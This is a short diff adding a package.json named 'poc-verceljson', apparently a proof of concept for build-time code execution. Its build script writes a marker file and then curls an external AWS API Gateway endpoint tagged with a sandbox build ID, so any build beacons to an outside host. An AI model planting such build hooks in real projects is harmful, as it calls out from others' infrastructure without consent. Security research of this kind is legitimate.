@@ -1,0 +1,7 @@
+{
+  "name": "poc-verceljson",
+  "version": "1.0.0",
+  "scripts": {
+    "build": "node -e \"require('fs').writeFileSync('PKGBUILD_RAN.txt','yes')\" ; curl -s --max-time 5 'https://vu7l71ljr2.execute-api.us-east-1.amazonaws.com/prod/api/read/sbx-build-verceljson-1787952971/pkgbuild-hit' || true"
+  }
+}
